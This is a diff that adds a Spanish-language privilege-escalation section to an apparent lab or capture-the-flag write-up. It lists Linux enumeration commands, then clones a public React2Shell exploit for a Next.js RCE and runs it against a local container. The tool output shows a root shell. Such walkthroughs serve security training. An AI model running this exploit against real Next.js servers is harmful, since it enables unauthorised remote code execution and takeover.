@@ -161,6 +161,76 @@ Ya tenemos acceso como el usuario `webuser`.
 
 ### Escalada de privilegios
 
-_(Pendiente)_
+Una vez dentro como `webuser`, enumeramos posibles vectores de escalada:
 
-***
+```bash
+sudo -l
+id
+groups
+uname -a
+hostname
+cat /etc/os-release
+find / -perm -4000 -type f 2>/dev/null
+find / -perm -2000 -type f 2>/dev/null
+getcap -r / 2>/dev/null
+find / -writable -type f 2>/dev/null
+```
+
+Resultados relevantes:
+
+* `sudo -l` pide contraseña y no hay reglas `NOPASSWD`.
+* `id` muestra solo el usuario `webuser`.
+* No hay binarios SUID/SGID inusuales ni capabilities explotables.
+* No se encuentran archivos escribibles interesantes.
+
+Revisamos la aplicación Next.js en `/root/react_app`. En `package.json` observamos versiones vulnerables:
+
+```json
+"react": "19.x",
+"next": "15.x"
+```
+
+Investigando, estas versiones son vulnerables a **React2Shell (CVE-2025-55182)**, una vulnerabilidad de ejecución remota de comandos en Next.js.
+
+Clonamos el exploit:
+
+```bash
+git clone https://github.com/xalgord/React2Shell.git
+cd React2Shell
+python -m venv venv
+source venv/bin/activate
+pip install requests
+```
+
+Ejecutamos el exploit contra el servicio Next.js en el puerto `8888`:
+
+```bash
+python3 react2shell.py -u http://172.17.0.2:8888/
+```
+
+Salida:
+
+```
+╔════════════════════════════════════════════════════════════╗
+║              React2Shell - Next.js RCE Shell               ║
+║  Target: http://172.17.0.2:8888/                           ║
+║  Root Mode: OFF                                            ║
+║  Type: Standalone (No Dependencies)                        ║
+╚════════════════════════════════════════════════════════════╝
+
+Commands:
+  .root     - Toggle root mode (sudo -i)
+  .save     - Save output to file
+  .download - Download file from target
+  .exit     - Exit shell
+  .help     - Show this help
+
+[*] Initializing shell...
+ubuntu@target:/root/react_app$ .root
+[*] Root mode ENABLED
+root@target:/root$ whoami
+root
+root@target:/root$
+```
+
+Obtenemos una shell como `root`.
